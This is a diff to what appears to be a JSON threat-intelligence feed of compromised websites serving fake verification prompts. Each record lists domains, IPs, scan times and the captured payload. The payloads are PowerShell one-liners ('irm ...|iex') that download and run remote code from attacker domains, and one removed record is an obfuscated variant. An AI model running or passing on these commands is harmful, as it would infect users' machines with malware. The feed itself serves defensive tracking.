@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "service998.remont-holodilnik-pralka.space",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/ac1692b11f08b680"
+    ],
+    "IP": [
+      "31.97.184.200"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/ac1692b11f08b680'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/ac1692b11f08b680"
+    ],
+    "ReportId": "cmxfkd33j01bn0omlqyiauz29",
+    "ScannedAt": "2026-12-09T03:23:42.489000+00:00"
+  },
+  {
     "UrlDomain": "designsister.com.au",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -8499,203 +8518,5 @@
     ],
     "ReportId": "cmx47rwh60fwf0omlg44t9sys",
     "ScannedAt": "2026-12-01T04:45:50.841000+00:00"
-  },
-  {
-    "UrlDomain": "physiosparks.com",
-    "DeliveryUrl": [
-      "apyo.org"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "198.187.29.122"
-    ],
-    "Related": [],
-    "Payload": "powershell \"for(){$tkud={&($($xlql='';(0x69, 0x65, 0x78)|%{$xlql=$xlql+[char]$_};$xlql)) $($u='https://' + 'apyo[.]org/Lhe0'; & {&($($ypxt='';(0x69, 0x72, 0x6d)|%{$ypxt=$ypxt+[char]$_};$ypxt)) $u})}; $x={& $tkud}; & $x;break}\"",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmx450gpp0fq20omlq65gehve",
-    "ScannedAt": "2026-12-01T03:28:31.458000+00:00"
-  },
-  {
-    "UrlDomain": "bruno-heinemann.gue-be.be",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/679e1bde16ae6170"
-    ],
-    "IP": [
-      "162.144.12.217"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29934922",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=6c720afc26340f39e9f29e7b7f48d8581b0b5f3c1f4d4716&amp;_v=29934922",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/679e1bde16ae6170'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/679e1bde16ae6170"
-    ],
-    "ReportId": "cmx44t17h0fd30oml163rb9ib",
-    "ScannedAt": "2026-12-01T03:22:44.777000+00:00"
-  },
-  {
-    "UrlDomain": "manoiq.lt",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/d68fc43cc30f162c"
-    ],
-    "IP": [
-      "79.98.26.113"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29934912",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29934912",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/d68fc43cc30f162c'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/d68fc43cc30f162c"
-    ],
-    "ReportId": "cmx44gj5k0eu80oml5or00qyn",
-    "ScannedAt": "2026-12-01T03:13:01.464000+00:00"
-  },
-  {
-    "UrlDomain": "www.vsigndsc.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/a32fff23a65c0122"
-    ],
-    "IP": [
-      "162.241.148.226"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/api.php?s=cdd18bdc133f96ea52b911255124110acaaa1da15c2c41cf&amp;_v=29934910",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/a32fff23a65c0122'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/a32fff23a65c0122"
-    ],
-    "ReportId": "cmx44ekdq0ep80omlfpkwegwt",
-    "ScannedAt": "2026-12-01T03:11:29.772000+00:00"
-  },
-  {
-    "UrlDomain": "premierpolytech.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/2f352e752a80f71f"
-    ],
-    "IP": [
-      "162.159.137.9"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29934909",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&_v=29934909",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/2f352e752a80f71f'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/2f352e752a80f71f"
-    ],
-    "ReportId": "cmx44ebc20eoh0omlff2bdvig",
-    "ScannedAt": "2026-12-01T03:11:17.928000+00:00"
-  },
-  {
-    "UrlDomain": "p7criativo.com.br",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/5c5b75ec2d7cfce6"
-    ],
-    "IP": [
-      "172.67.176.224"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/api.php?s=d337fe5678dbf1893653249a44964fe325f0428d2f4be1ae&amp;_v=29934910",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=d337fe5678dbf1893653249a44964fe325f0428d2f4be1ae&_v=29934910",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/5c5b75ec2d7cfce6'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/5c5b75ec2d7cfce6"
-    ],
-    "ReportId": "cmx44d5o50elt0omlc7wbw5hc",
-    "ScannedAt": "2026-12-01T03:10:24.044000+00:00"
-  },
-  {
-    "UrlDomain": "www.seo-techs.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/f875d107716de394"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/api.php?s=fd31a7ad950e56856e09dcb32f0fc58caec1ad7da5c91b0a&amp;_v=29934908",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/f875d107716de394'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/f875d107716de394"
-    ],
-    "ReportId": "cmx44avyr0eh30oml5ply8496",
-    "ScannedAt": "2026-12-01T03:08:38.160000+00:00"
-  },
-  {
-    "UrlDomain": "topspinpro.com.br",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/373054c18c41f1b0"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [],
-    "Payload": "irm 'codes-veri.beer/373054c18c41f1b0'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/373054c18c41f1b0"
-    ],
-    "ReportId": "cmx443r740e5k0oml5c2gq4q5",
-    "ScannedAt": "2026-12-01T03:03:05.376000+00:00"
   }
 ]
